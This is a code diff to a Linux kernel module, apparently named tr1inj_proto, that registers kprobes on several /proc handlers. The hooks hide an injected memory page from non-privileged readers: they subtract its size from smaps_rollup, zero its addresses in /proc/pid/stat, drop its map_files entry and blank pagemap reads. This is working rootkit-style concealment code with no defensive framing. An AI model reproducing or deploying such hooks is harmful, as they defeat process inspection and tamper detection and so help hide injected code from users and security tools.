@@ -46,6 +46,8 @@
 #include <linux/percpu.h>
 #include <linux/moduleparam.h>
 #include <linux/string.h>
+#include <linux/dcache.h>
+#include <linux/limits.h>
 #include <asm/cacheflush.h>
 #include <asm/processor.h>
 
@@ -577,12 +579,369 @@ static struct kretprobe proto_task_mem_kp = {
 	.kp.symbol_name = "task_mem",
 };
 
+static unsigned long proto_dentry_numeric_pid(const struct dentry *dentry)
+{
+	const char *name;
+	unsigned int len, i;
+	unsigned long v = 0;
+
+	if (!dentry)
+		return 0;
+	name = dentry->d_name.name;
+	len = dentry->d_name.len;
+	if (!name || !len || len > 10)
+		return 0;
+	for (i = 0; i < len; i++) {
+		if (name[i] < '0' || name[i] > '9')
+			return 0;
+		v = v * 10 + (unsigned long)(name[i] - '0');
+	}
+	return v;
+}
+
+static unsigned long proto_file_proc_pid(const struct file *file)
+{
+	const struct dentry *dentry;
+
+	if (!file)
+		return 0;
+	dentry = file->f_path.dentry;
+	if (!dentry || !dentry->d_parent)
+		return 0;
+	return proto_dentry_numeric_pid(dentry->d_parent);
+}
+
+static unsigned int proto_pid_hidden_pages(unsigned long pid)
+{
+	struct proto_map *m;
+	unsigned int pages = 0;
+
+	if (!pid)
+		return 0;
+	spin_lock(&proto_maps_lock);
+	list_for_each_entry(m, &proto_maps, link) {
+		if ((unsigned long)m->pid == pid)
+			pages++;
+	}
+	spin_unlock(&proto_maps_lock);
+	return pages;
+}
+
+static bool proto_pid_hidden_range(unsigned long pid, unsigned long *start,
+				   unsigned long *end)
+{
+	struct proto_map *m;
+	bool found = false;
+
+	if (!pid)
+		return false;
+	spin_lock(&proto_maps_lock);
+	list_for_each_entry(m, &proto_maps, link) {
+		if ((unsigned long)m->pid == pid) {
+			*start = m->addr;
+			*end = m->addr + PAGE_SIZE;
+			found = true;
+			break;
+		}
+	}
+	spin_unlock(&proto_maps_lock);
+	return found;
+}
+
+static bool proto_task_hidden_range(const struct task_struct *task,
+				    unsigned long *start,
+				    unsigned long *end)
+{
+	struct proto_map *m;
+	bool found = false;
+
+	if (!task)
+		return false;
+	spin_lock(&proto_maps_lock);
+	list_for_each_entry(m, &proto_maps, link) {
+		if (m->task == task) {
+			*start = m->addr;
+			*end = m->addr + PAGE_SIZE;
+			found = true;
+			break;
+		}
+	}
+	spin_unlock(&proto_maps_lock);
+	return found;
+}
+
+/*
+ * smaps_rollup sums every VMA in the target mm. Our special mapping page
+ * contributes Size/Rss/Pss/Private_Clean/Referenced. Subtract the hidden
+ * page count from those fields in the seq_file buffer.
+ */
+struct proto_rollup_data {
+	struct seq_file *m;
+	size_t start;
+	unsigned int pages;
+};
+
+static int smaps_rollup_pre(struct kretprobe_instance *ri,
+			    struct pt_regs *regs)
+{
+	struct proto_rollup_data *d = (struct proto_rollup_data *)ri->data;
+	struct seq_file *m = (struct seq_file *)regs->regs[0];
+
+	d->m = m;
+	d->start = m ? m->count : 0;
+	d->pages = 0;
+	if (m && proto_reader_hides(m))
+		d->pages = proto_pid_hidden_pages(proto_file_proc_pid(m->file));
+	return 0;
+}
+
+static int smaps_rollup_ret(struct kretprobe_instance *ri,
+			    struct pt_regs *regs)
+{
+	struct proto_rollup_data *d = (struct proto_rollup_data *)ri->data;
+	unsigned long sub_kb;
+
+	(void)regs;
+	if (!d->pages || !d->m || !d->m->buf || d->m->count < d->start)
+		return 0;
+	sub_kb = (unsigned long)d->pages << (PAGE_SHIFT - 10);
+	proto_sub_field(d->m->buf, d->start, d->m->count, "Size:", sub_kb);
+	proto_sub_field(d->m->buf, d->start, d->m->count, "Rss:", sub_kb);
+	proto_sub_field(d->m->buf, d->start, d->m->count, "Pss:", sub_kb);
+	proto_sub_field(d->m->buf, d->start, d->m->count, "Private_Clean:",
+			sub_kb);
+	proto_sub_field(d->m->buf, d->start, d->m->count, "Referenced:",
+			sub_kb);
+	return 0;
+}
+
+static struct kretprobe proto_rollup_kp = {
+	.entry_handler = smaps_rollup_pre,
+	.handler = smaps_rollup_ret,
+	.data_size = sizeof(struct proto_rollup_data),
+	.maxactive = PROTO_MAXACTIVE,
+	.kp.symbol_name = "show_smaps_rollup",
+};
+
+static bool proto_stat_pointer_field(int field)
+{
+	switch (field) {
+	case 26: /* startcode */
+	case 27: /* endcode */
+	case 28: /* startstack */
+	case 29: /* kstkesp */
+	case 30: /* kstkeip */
+	case 45: /* start_data */
+	case 46: /* end_data */
+	case 47: /* start_brk */
+	case 48: /* arg_start */
+	case 49: /* arg_end */
+	case 50: /* env_start */
+	case 51: /* env_end */
+		return true;
+	default:
+		return false;
+	}
+}
+
+static void proto_sanitize_stat(char *buf, size_t start, size_t end,
+				unsigned long hs, unsigned long he)
+{
+	size_t i = start, close_pos = start;
+	bool saw_close = false;
+	int idx = 0;
+
+	for (i = start; i < end; i++) {
+		if (buf[i] == ')') {
+			close_pos = i;
+			saw_close = true;
+		}
+	}
+	if (!saw_close)
+		return;
+	i = close_pos + 1;
+	while (i < end) {
+		size_t ts, te, q;
+		unsigned long val = 0;
+		bool digits = true;
+
+		while (i < end && (buf[i] == ' ' || buf[i] == '\t'))
+			i++;
+		if (i >= end || buf[i] == '\n')
+			break;
+		ts = i;
+		while (i < end && buf[i] != ' ' && buf[i] != '\t' &&
+		       buf[i] != '\n')
+			i++;
+		te = i;
+		if (proto_stat_pointer_field(idx + 3)) {
+			for (q = ts; q < te; q++) {
+				if (buf[q] < '0' || buf[q] > '9') {
+					digits = false;
+					break;
+				}
+				val = val * 10 + (unsigned long)(buf[q] - '0');
+			}
+			if (digits && val >= hs && val < he) {
+				for (q = ts; q < te; q++) {
+					if (buf[q] >= '0' && buf[q] <= '9')
+						buf[q] = '0';
+				}
+			}
+		}
+		idx++;
+	}
+}
+
+struct proto_stat_data {
+	struct seq_file *m;
+	size_t start;
+	unsigned long hs;
+	unsigned long he;
+	bool hide;
+};
+
+static int do_task_stat_pre(struct kretprobe_instance *ri,
+			    struct pt_regs *regs)
+{
+	struct proto_stat_data *d = (struct proto_stat_data *)ri->data;
+	struct seq_file *m = (struct seq_file *)regs->regs[0];
+	struct task_struct *task = (struct task_struct *)regs->regs[3];
+
+	d->m = m;
+	d->start = m ? m->count : 0;
+	d->hide = false;
+	if (m && task && proto_reader_hides(m) &&
+	    proto_task_hidden_range(task, &d->hs, &d->he))
+		d->hide = true;
+	return 0;
+}
+
+static int do_task_stat_ret(struct kretprobe_instance *ri,
+			    struct pt_regs *regs)
+{
+	struct proto_stat_data *d = (struct proto_stat_data *)ri->data;
+
+	(void)regs;
+	if (!d->hide || !d->m || !d->m->buf || d->m->count <= d->start)
+		return 0;
+	proto_sanitize_stat(d->m->buf, d->start, d->m->count, d->hs,
+			    d->he);
+	return 0;
+}
+
+static struct kretprobe proto_stat_kp = {
+	.entry_handler = do_task_stat_pre,
+	.handler = do_task_stat_ret,
+	.data_size = sizeof(struct proto_stat_data),
+	.maxactive = PROTO_MAXACTIVE,
+	.kp.symbol_name = "do_task_stat",
+};
+
+static void proto_kprobe_noop_post(struct kprobe *p, struct pt_regs *regs,
+				   unsigned long flags)
+{
+	(void)p;
+	(void)regs;
+	(void)flags;
+}
+
+/*
+ * proc_map_files_readdir() emits each VMA with proc_fill_cache(). Skip that
+ * call for our hidden range when the map_files opener is a UID 10000+ reader.
+ */
+static int map_files_fill_pre(struct kprobe *p, struct pt_regs *regs)
+{
+	struct file *file = (struct file *)regs->regs[0];
+	struct dentry *dentry;
+	const char *name;
+	unsigned int len;
+	unsigned long pid, hs, he;
+	char expected[40];
+	int elen;
+
+	(void)p;
+	if (!proto_file_hides(file))
+		return 0;
+	dentry = file->f_path.dentry;
+	if (!dentry || dentry->d_name.len != 9 ||
+	    memcmp(dentry->d_name.name, "map_files", 9) != 0 ||
+	    !dentry->d_parent)
+		return 0;
+	pid = proto_dentry_numeric_pid(dentry->d_parent);
+	if (!proto_pid_hidden_range(pid, &hs, &he))
+		return 0;
+	name = (const char *)regs->regs[2];
+	len = (unsigned int)regs->regs[3];
+	if (!name)
+		return 0;
+	elen = snprintf(expected, sizeof(expected), "%lx-%lx", hs, he);
+	if (elen <= 0 || len != (unsigned int)elen ||
+	    memcmp(name, expected, len) != 0)
+		return 0;
+	/* Return true to readdir, skipping proc_fill_cache and its dir_emit. */
+	regs->regs[0] = 1;
+	regs->pc = regs->regs[30];
+	return 1;
+}
+
+static struct kprobe proto_fill_cache_kp = {
+	.pre_handler = map_files_fill_pre,
+	.post_handler = proto_kprobe_noop_post,
+	.symbol_name = "proc_fill_cache",
+};
+
+/*
+ * A hidden reader's pagemap_read covering our VMA gets count=0, so the
+ * function returns 0 without copying any entry to user memory.
+ */
+static int pagemap_read_pre(struct kprobe *p, struct pt_regs *regs)
+{
+	struct file *file = (struct file *)regs->regs[0];
+	unsigned long count = (unsigned long)regs->regs[2];
+	loff_t *ppos = (loff_t *)regs->regs[3];
+	unsigned long pid, hs, he, start, end, entries;
+	u64 off;
+
+	(void)p;
+	if (!count || !ppos || !proto_file_hides(file))
+		return 0;
+	pid = proto_file_proc_pid(file);
+	if (!pid || !proto_pid_hidden_range(pid, &hs, &he))
+		return 0;
+	if ((count & 7) || (count >> 3) > (ULONG_MAX / PAGE_SIZE))
+		return 0;
+	off = READ_ONCE(*ppos);
+	if (off < 0 || (off & 7))
+		return 0;
+	if ((u64)(off >> 3) > (u64)(ULONG_MAX >> PAGE_SHIFT))
+		return 0;
+	start = (unsigned long)((u64)(off >> 3) << PAGE_SHIFT);
+	entries = count >> 3;
+	end = start + entries * PAGE_SIZE;
+	if (end < start)
+		return 0;
+	if (start < he && end > hs)
+		regs->regs[2] = 0;
+	return 0;
+}
+
+static struct kprobe proto_pagemap_kp = {
+	.pre_handler = pagemap_read_pre,
+	.post_handler = proto_kprobe_noop_post,
+	.symbol_name = "pagemap_read",
+};
+
 static bool proto_procmap_registered;
 static bool proto_query_registered;
 static bool proto_query_fallback_registered;
 static bool proto_statm_gate_registered;
 static bool proto_statm_registered;
 static bool proto_task_mem_registered;
+static bool proto_rollup_registered;
+static bool proto_stat_registered;
+static bool proto_fill_cache_registered;
+static bool proto_pagemap_registered;
 
 static unsigned int proto_probe_missed_total(void)
 {
@@ -603,6 +962,14 @@ static unsigned int proto_probe_missed_total(void)
 		total += READ_ONCE(proto_statm_kp.nmissed);
 	if (proto_task_mem_registered)
 		total += READ_ONCE(proto_task_mem_kp.nmissed);
+	if (proto_rollup_registered)
+		total += READ_ONCE(proto_rollup_kp.nmissed);
+	if (proto_stat_registered)
+		total += READ_ONCE(proto_stat_kp.nmissed);
+	if (proto_fill_cache_registered)
+		total += READ_ONCE(proto_fill_cache_kp.nmissed);
+	if (proto_pagemap_registered)
+		total += READ_ONCE(proto_pagemap_kp.nmissed);
 	return total;
 }
 
@@ -620,6 +987,22 @@ module_param_cb(hide_lost, &proto_lost_ops, NULL, 0444);
 
 static void proto_unregister_probes(void)
 {
+	if (proto_pagemap_registered) {
+		unregister_kprobe(&proto_pagemap_kp);
+		proto_pagemap_registered = false;
+	}
+	if (proto_fill_cache_registered) {
+		unregister_kprobe(&proto_fill_cache_kp);
+		proto_fill_cache_registered = false;
+	}
+	if (proto_stat_registered) {
+		unregister_kretprobe(&proto_stat_kp);
+		proto_stat_registered = false;
+	}
+	if (proto_rollup_registered) {
+		unregister_kretprobe(&proto_rollup_kp);
+		proto_rollup_registered = false;
+	}
 	if (proto_task_mem_registered) {
 		unregister_kretprobe(&proto_task_mem_kp);
 		proto_task_mem_registered = false;
@@ -1060,6 +1443,35 @@ static int __init proto_init(void)
 		pr_warn("tr1inj_proto: task_mem unavailable: %d\n", ret);
 	} else {
 		proto_task_mem_registered = true;
+	}
+
+	ret = register_kretprobe(&proto_rollup_kp);
+	if (ret) {
+		pr_warn("tr1inj_proto: show_smaps_rollup unavailable: %d\n",
+			ret);
+	} else {
+		proto_rollup_registered = true;
+	}
+
+	ret = register_kretprobe(&proto_stat_kp);
+	if (ret) {
+		pr_warn("tr1inj_proto: do_task_stat unavailable: %d\n", ret);
+	} else {
+		proto_stat_registered = true;
+	}
+
+	ret = register_kprobe(&proto_fill_cache_kp);
+	if (ret) {
+		pr_warn("tr1inj_proto: proc_fill_cache unavailable: %d\n", ret);
+	} else {
+		proto_fill_cache_registered = true;
+	}
+
+	ret = register_kprobe(&proto_pagemap_kp);
+	if (ret) {
+		pr_warn("tr1inj_proto: pagemap_read unavailable: %d\n", ret);
+	} else {
+		proto_pagemap_registered = true;
 	}
 
 	ret = misc_register(&proto_dev);
